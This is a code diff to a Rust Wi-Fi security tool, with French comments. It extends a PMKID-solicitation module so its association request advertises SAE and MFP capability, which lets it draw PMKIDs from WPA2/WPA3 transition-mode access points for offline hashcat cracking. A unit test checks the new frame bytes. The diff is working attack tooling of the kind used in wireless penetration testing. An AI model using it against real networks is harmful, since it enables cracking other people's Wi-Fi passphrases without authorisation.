@@ -12,6 +12,16 @@
 //! déjà repéré par le pipeline existant (`capture::start` + `crackexport::to_22000`/F3,
 //! `handshake.rs`/F2) : ce module **n'ajoute aucune capture**, il n'émet que la sollicitation.
 //!
+//! # WPA3 — compat mode transition seulement, pas de vraie SAE
+//! Le RSN IE annonce PSK **et** SAE (+ MFPC) pour passer les AP en mode transition
+//! WPA2/WPA3 sans se faire rejeter comme client non conforme, mais l'authentification émise
+//! reste open-system + WPA2-PSK : aucune poignée de main SAE (Dragonfly Commit/Confirm) n'est
+//! implémentée. Un vrai AP SAE-only refusera donc toujours. Noté pour plus tard si besoin :
+//! implémenter SAE serait un module crypto à part entière (dérivation du mot de passe en
+//! élément de courbe elliptique, échange Commit/Confirm), et même réussi, le PMKID qui en
+//! sortirait ne se crackerait pas hors-ligne comme un PMKID WPA2-PSK (le PMK SAE ne dérive pas
+//! directement de la passphrase).
+//!
 //! # Pipeline d'usage
 //! 1. Démarrer une capture sur le canal de l'AP ([`crate::capture::start`]).
 //! 2. Appeler [`solicit`] (ou la commande `pmkid_solicit`) avec le BSSID/SSID visés.
@@ -53,12 +63,19 @@ fn assoc_request_frame(sa: [u8; 6], bssid: [u8; 6], ssid: &str) -> Vec<u8> {
     f.push(8);
     f.extend_from_slice(&[0x82, 0x84, 0x8b, 0x96, 0x0c, 0x12, 0x18, 0x24]); // 1,2,5.5,11(basic)+6,9,12,18 Mbps
 
-    let rsn: [u8; 20] = [
+    // AKM PSK (00:0f:ac:2) + SAE (00:0f:ac:8) tous les deux annoncés : sur un AP en mode
+    // transition WPA2/WPA3, ça nous laisse passer par le PSK legacy (pas de crypto SAE
+    // implémentée ici) sans se faire rejeter comme client non conforme. RSN capabilities
+    // MFPC (0x0080) posé pour la même raison : la transition WPA3 exige MFP au moins
+    // « capable » côté client. Vraie poignée de main SAE (Commit/Confirm, Dragonfly) : hors
+    // scope pour l'instant (cf. docs/jalon0-validation.md), et de toute façon un PMKID obtenu
+    // via SAE ne se crackerait pas hors-ligne comme un PMKID WPA2-PSK.
+    let rsn: [u8; 24] = [
         0x01, 0x00, // version 1
         0x00, 0x0f, 0xac, 0x04, // group cipher : CCMP
         0x01, 0x00, 0x00, 0x0f, 0xac, 0x04, // pairwise count=1 : CCMP
-        0x01, 0x00, 0x00, 0x0f, 0xac, 0x02, // AKM count=1 : PSK
-        0x00, 0x00, // RSN capabilities
+        0x02, 0x00, 0x00, 0x0f, 0xac, 0x02, 0x00, 0x0f, 0xac, 0x08, // AKM count=2 : PSK, SAE
+        0x80, 0x00, // RSN capabilities : MFPC
     ];
     f.push(48); // tag RSN
     f.push(rsn.len() as u8);
@@ -133,6 +150,22 @@ mod tests {
         assert_eq!(&f[ssid_tag_offset + 2..ssid_tag_offset + 7], b"LabAP");
         // tag RSN présent quelque part après, avec AKM PSK (00 0f ac 02).
         assert!(f.windows(4).any(|w| w == [0x00, 0x0f, 0xac, 0x02]));
+    }
+
+    #[test]
+    fn assoc_request_advertises_sae_akm_and_mfpc_for_transition_mode() {
+        let f = assoc_request_frame([0xaa; 6], [0xbb; 6], "LabAP");
+        // AKM SAE (00 0f ac 08), pour interopérer avec un AP en mode transition WPA2/WPA3
+        // sans implémenter la vraie poignée de main SAE (cf. doc du module).
+        assert!(f.windows(4).any(|w| w == [0x00, 0x0f, 0xac, 0x08]));
+        // RSN capabilities : bit MFPC (0x0080) posé.
+        let rsn_tag_offset = f.iter().position(|&b| b == 48).expect("tag RSN absent");
+        let rsn_len = f[rsn_tag_offset + 1] as usize;
+        let caps = u16::from_le_bytes([
+            f[rsn_tag_offset + 2 + rsn_len - 2],
+            f[rsn_tag_offset + 2 + rsn_len - 1],
+        ]);
+        assert_eq!(caps & 0x0080, 0x0080);
     }
 
     #[test]
